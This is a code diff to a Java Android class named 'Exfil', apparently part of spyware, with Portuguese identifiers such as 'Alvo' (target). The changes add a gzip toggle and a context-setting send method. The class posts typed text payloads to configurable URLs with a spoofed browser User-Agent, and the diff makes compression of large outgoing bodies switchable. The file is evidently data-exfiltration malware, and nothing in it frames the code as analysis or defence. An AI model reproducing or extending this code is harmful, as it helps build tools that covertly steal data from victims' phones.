@@ -47,8 +47,23 @@ public final class Exfil {
         if (p != null) p.edit().putString("url2", nz(url)).apply();
     }
 
+    public static void usarGzip(boolean ligado) {
+        SharedPreferences p = prefs();
+        if (p != null) p.edit().putBoolean("gzip", ligado).apply();
+    }
+
+    private static boolean gzipAtivo() {
+        SharedPreferences p = prefs();
+        return p != null && p.getBoolean("gzip", true);
+    }
+
     public static void sendThis(String tipo, String texto) { enviar(tipo, texto, false); }
     public static void urgente(String tipo, String texto) { enviar(tipo, texto, true); }
+
+    public static void send(Context c, String tipo, String texto) {
+        if (c != null) Alvo.setCtx(c);
+        enviar(tipo, texto, false);
+    }
 
     public static void enviar(String tipo, String texto, boolean prioridade) {
         if (texto == null || texto.isEmpty()) return;
@@ -183,7 +198,7 @@ public final class Exfil {
             c.setInstanceFollowRedirects(true);
             c.setRequestProperty("Content-Type", "application/json; charset=utf-8");
             c.setRequestProperty("User-Agent", "Mozilla/5.0 (Linux; Android " + Build.VERSION.RELEASE + ")");
-            if (corpo.length > 900) {
+            if (corpo.length > 900 && gzipAtivo()) {
                 byte[] z = gzip(corpo);
                 if (z != null) {
                     corpo = z;
